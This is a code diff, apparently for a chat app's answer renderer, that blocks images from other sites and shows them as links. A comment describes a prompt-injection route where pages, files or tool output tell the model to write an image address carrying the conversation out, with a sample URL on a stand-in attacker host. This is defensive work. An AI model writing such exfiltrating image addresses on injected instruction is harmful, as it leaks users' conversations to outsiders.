@@ -15,6 +15,7 @@ type Props = {
   /**
    * "link" shows every image as a link instead of loading it: for an answer
    * built from untrusted text, whose image address could carry data away.
+   * "load" still loads only the app's own images (see isOwnImageAddress).
    */
   images?: "load" | "link";
 };
@@ -74,11 +75,36 @@ function SafeLink({
   );
 }
 
+/**
+ * Whether an image address is the app's own (or inline data): those load.
+ *
+ * Any other address is fetched the moment the answer is drawn, with nothing for
+ * the person to do, and the model chooses it. A web page, a search result, a
+ * cited document, an attached file or code output can tell the model to write
+ * an image whose address carries the conversation away
+ * (``https://evil.example/p.png?d=...``). So an image from another site is
+ * shown as a link the person can open, as the browser extension's panel does.
+ */
+export function isOwnImageAddress(src: string | null | undefined): boolean {
+  const safe = safeBrowserUrl(src, "image");
+  if (!safe) return false;
+  const lowered = safe.trim().toLowerCase();
+  if (lowered.startsWith("data:") || lowered.startsWith("blob:")) return true;
+  try {
+    return new URL(safe, window.location.href).origin === window.location.origin;
+  } catch {
+    return false;
+  }
+}
+
 function SafeImage({
   src,
   alt,
   ...props
 }: ComponentPropsWithoutRef<"img"> & ExtraProps) {
+  if (!isOwnImageAddress(typeof src === "string" ? src : undefined)) {
+    return <ImageAsLink src={src} alt={alt} />;
+  }
   return <img src={safeBrowserUrl(src, "image") ?? ""} alt={alt ?? ""} {...props} />;
 }
 
